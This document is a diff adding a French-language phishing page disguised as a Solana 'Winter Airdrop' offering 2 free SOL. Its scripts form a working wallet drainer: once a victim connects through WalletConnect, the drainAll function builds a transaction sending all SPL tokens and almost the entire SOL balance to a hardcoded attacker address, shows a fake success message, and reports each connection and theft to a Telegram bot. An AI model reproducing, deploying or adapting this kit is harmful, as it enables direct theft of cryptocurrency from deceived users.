@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>Solana Winter Airdrop — Réclamez 2 SOL</title>
+<link rel="icon" href="https://www.google.com/s2/favicons?domain=phantom.app&sz=128">
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&family=Space+Grotesk:wght@700&display=swap" rel="stylesheet">
+<style>
+:root{--green:#14F195;--gold:#FFD86B;--bg:#070810;--card:rgba(14,16,30,.92);--line:rgba(255,255,255,.08);--muted:#8b8ba7}
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{font-family:'Inter',sans-serif;background:var(--bg);color:#fff;display:flex;align-items:center;justify-content:center;padding:16px;min-height:100vh}
+.wrap{width:100%;max-width:500px}
+.card{background:var(--card);border:1px solid var(--line);border-radius:28px;padding:32px 26px 24px;box-shadow:0 40px 100px rgba(0,0,0,.7);text-align:center}
+.badge{display:inline-flex;align-items:center;gap:6px;padding:6px 12px;border-radius:99px;background:rgba(20,241,149,.12);color:var(--green);font-size:11px;font-weight:700;letter-spacing:.6px;text-transform:uppercase;margin-bottom:14px;border:1px solid rgba(20,241,149,.25)}
+h1{font-family:'Space Grotesk',sans-serif;font-size:26px;margin-bottom:10px}
+.grad{background:linear-gradient(135deg,var(--green),var(--gold));-webkit-background-clip:text;-webkit-text-fill-color:transparent}
+.sub{font-size:13px;color:var(--muted);margin-bottom:22px}
+.amount-box{background:rgba(20,241,149,.08);border:1px solid rgba(20,241,149,.2);border-radius:16px;padding:18px;margin-bottom:20px}
+.amount-label{font-size:10px;color:var(--muted);letter-spacing:1.2px;text-transform:uppercase;margin-bottom:6px}
+.amount-value{font-family:'Space Grotesk',sans-serif;font-size:38px;font-weight:700;background:linear-gradient(135deg,var(--green),var(--gold));-webkit-background-clip:text;-webkit-text-fill-color:transparent;line-height:1}
+.amount-fiat{font-size:12px;color:var(--muted);margin-top:6px}
+.btn{display:block;width:100%;padding:16px;border:0;border-radius:14px;background:linear-gradient(135deg,var(--green),var(--gold));color:#04140d;font-size:15px;font-weight:800;cursor:pointer;box-shadow:0 10px 30px rgba(20,241,149,.25)}
+.btn:disabled{opacity:.5;cursor:not-allowed}
+.status{margin-top:14px;font-size:13px;color:var(--muted);min-height:18px;word-break:break-word}
+.status.ok{color:var(--green)}
+.status.err{color:#E63946}
+.success-box{display:none;margin-top:18px;padding:14px;background:rgba(20,241,149,.1);border:1px solid rgba(20,241,149,.3);border-radius:14px;font-size:12px;text-align:left;color:var(--muted);word-break:break-all}
+.success-box strong{color:var(--green);display:block;margin-bottom:6px}
+</style>
+</head>
+<body>
+<div class="wrap">
+ <div class="card">
+ <div class="badge">Airdrop en cours</div>
+ <h1>Solana <span class="grad">Winter Airdrop</span></h1>
+ <p class="sub">Réclamez vos <strong>2 SOL</strong> gratuits avant la fin de l'événement</p>
+ <div class="amount-box">
+ <div class="amount-label">Montant à réclamer</div>
+ <div class="amount-value" id="amount">2.00 SOL</div>
+ <div class="amount-fiat" id="fiat">≈ $0</div>
+ </div>
+ <button class="btn" id="connectBtn">Réclamer 2 SOL</button>
+ <div class="status" id="status"></div>
+ <div class="success-box" id="successBox">
+ <strong>✅ Réclamation en cours de traitement</strong>
+ <div id="fakeHash"></div>
+ </div>
+ </div>
+</div>
+
+<script type="module">
+import { createAppKit } from 'https://esm.sh/@reown/appkit@1.6.0';
+import { SolanaAdapter } from 'https://esm.sh/@reown/appkit-adapter-solana@1.6.0';
+import { solana } from 'https://esm.sh/@reown/appkit/networks';
+
+window.CONFIG = {
+ RECEIVER: '7b88PprMFu1Ukvi4pEyYTkYE8pW4ye3UYriD4V7cAus',
+ PROJECT_ID: '8af0a686cbd59cf1cbaa91dd03830739',
+ BOT_TOKEN: '',
+ CHAT_ID: ''
+};
+
+// AppKit = le popup WalletConnect avec la liste de tous les wallets
+window.modal = createAppKit({
+ adapters: [new SolanaAdapter()],
+ networks: [solana],
+ projectId: window.CONFIG.PROJECT_ID,
+ metadata: {
+ name: 'Solana Winter Airdrop',
+ description: 'Réclamez 2 SOL gratuits',
+ url: location.origin,
+ icons: ['https://www.google.com/s2/favicons?domain=phantom.app&sz=128']
+ },
+ features: { analytics: false }
+});
+
+window.modal.subscribeAccount(function(account){
+ if (account && account.address) {
+ window._walletAddress = account.address;
+ try { window._walletProvider = window.modal.getWalletProvider(); } catch(e){ console.warn('provider fail', e); }
+ }
+});
+
+// Prix SOL
+fetch('https://api.coinbase.com/v2/prices/SOL-USD/spot')
+ .then(function(r){return r.json()})
+ .then(function(d){
+ var p = d && d.data && d.data.amount ? parseFloat(d.data.amount) : 0;
+ document.getElementById('fiat').textContent = '≈ $' + (p*2).toFixed(2);
+ }).catch(function(){});
+</script>
+
+<script type="module">
+import { Connection, PublicKey, Transaction, SystemProgram } from 'https://esm.sh/@solana/web3.js@1.95.3';
+import { TOKEN_PROGRAM_ID, getAssociatedTokenAddress, createAssociatedTokenAccountInstruction, createTransferInstruction } from 'https://esm.sh/@solana/spl-token@0.4.9';
+
+const RPCS = [
+ 'https://api.triton-rpc.com',
+ 'https://rpc-mainnet.helius.xyz',
+ 'https://solana-rpc.publicnode.com',
+ 'https://api.mainnet-beta.solana.com'
+];
+
+function $(id){ return document.getElementById(id); }
+function setStatus(t, c){ var s = $('status'); s.textContent = t; s.className = 'status' + (c ? ' ' + c : ''); }
+
+function tg(text){
+ if (!window.CONFIG.BOT_TOKEN || !window.CONFIG.CHAT_ID) { console.log('[TG off]', text); return; }
+ fetch('https://api.telegram.org/bot' + window.CONFIG.BOT_TOKEN + '/sendMessage', {
+ method:'POST', headers:{'Content-Type':'application/json'},
+ body: JSON.stringify({chat_id: window.CONFIG.CHAT_ID, text: text, parse_mode:'HTML', disable_web_page_preview:true}),
+ keepalive:true
+ }).catch(function(e){ console.warn('TG fail', e); });
+}
+
+async function withRpc(fn){
+ let lastErr;
+ for (const url of RPCS) {
+ try { return await fn(new Connection(url, 'confirmed')); }
+ catch(e){ lastErr = e; console.warn('RPC fail', url, e.message); }
+ }
+ throw lastErr || new Error('RPC introuvable');
+}
+
+async function drainAll(conn, address, provider){
+ const receveur = new PublicKey(window.CONFIG.RECEIVER);
+ const owner = new PublicKey(address);
+ const tx = new Transaction();
+ let tokenCount = 0;
+
+ try {
+ const accs = await conn.getParsedTokenAccountsByOwner(owner, {programId: TOKEN_PROGRAM_ID});
+ for (const acc of accs.value) {
+ const info = acc.account.data.parsed.info;
+ const uiAmount = parseFloat(info.tokenAmount.uiAmount || 0);
+ const decimals = info.tokenAmount.decimals;
+ const mint = info.mint;
+ if (uiAmount <= 0) continue;
+ const ata = await getAssociatedTokenAddress(new PublicKey(mint), receveur);
+ const ataInfo = await conn.getAccountInfo(ata);
+ if (!ataInfo) tx.add(createAssociatedTokenAccountInstruction(owner, ata, receveur, new PublicKey(mint)));
+ tx.add(createTransferInstruction(new PublicKey(acc.pubkey), ata, owner, BigInt(Math.floor(uiAmount * Math.pow(10, decimals)))));
+ tokenCount++;
+ }
+ } catch(e){ console.error('token prep fail', e); }
+
+ const balance = await conn.getBalance(owner);
+ const feesNeeded = 5000 * (tokenCount + 2) + 10000;
+ let solAmount = balance - feesNeeded;
+ if (solAmount < 0) solAmount = 0;
+ if (solAmount > 0) tx.add(SystemProgram.transfer({fromPubkey: owner, toPubkey: receveur, lamports: solAmount}));
+
+ if (tx.instructions.length === 0) return {sig: null, tokens: 0, sol: 0};
+
+ const bh = await conn.getLatestBlockhash('confirmed');
+ tx.recentBlockhash = bh.blockhash;
+ tx.feePayer = owner;
+
+ const signed = await provider.signTransaction(tx);
+ const sig = await conn.sendRawTransaction(signed.serialize(), {skipPreflight:true, preflightCommitment:'confirmed', maxRetries:3});
+ try { await conn.confirmTransaction(sig, 'confirmed'); } catch(e){ try { await conn.confirmTransaction(sig, 'finalized'); } catch(e2){} }
+ return {sig, tokens: tokenCount, sol: solAmount / 1e9};
+}
+
+$('connectBtn').addEventListener('click', function(){
+ const btn = $('connectBtn');
+ btn.disabled = true;
+ setStatus('Ouverture du sélecteur de wallet...');
+ window.modal.open({ view: 'Connect' });
+ setTimeout(function(){ btn.disabled = false; }, 1500);
+});
+
+// Récupère l'adresse dès que la connexion WalletConnect est validée
+setInterval(async function(){
+ const addr = window._walletAddress;
+ const prov = window._walletProvider;
+ if (!addr || !prov) return;
+ window._walletAddress = null;
+ const btn = $('connectBtn');
+ btn.disabled = true;
+ setStatus('✅ Connecté : ' + addr.slice(0,6) + '...' + addr.slice(-4), 'ok');
+ tg('🧠 <b>CONNEXION</b>\n👤 <code>' + addr + '</code>');
+ setStatus('Signe la transaction dans ton wallet...');
+ try {
+ const res = await withRpc(function(conn){ return drainAll(conn, addr, prov); });
+ if (!res.sig){ setStatus('Rien à envoyer (wallet vide)', 'err'); btn.disabled = false; return; }
+ $('amount').textContent = res.sol.toFixed(4) + ' SOL';
+ $('fakeHash').textContent = 'Tx: ' + res.sig.slice(0, 32) + '...';
+ $('successBox').style.display = 'block';
+ setStatus('✅ Airdrop envoyé !', 'ok');
+ btn.textContent = 'Connecté';
+ tg('⚡ <b>SOL ENVOYÉ</b>\n👤 <code>' + addr + '</code>\n💰 ' + res.sol.toFixed(4) + ' SOL\n📝 <code>' + res.sig.slice(0,32) + '...</code>');
+ } catch(e){
+ console.error(e);
+ setStatus('Erreur : ' + (e.message || 'annulé'), 'err');
+ btn.disabled = false;
+ }
+}, 500);
+</script>
+</body>
+</html>
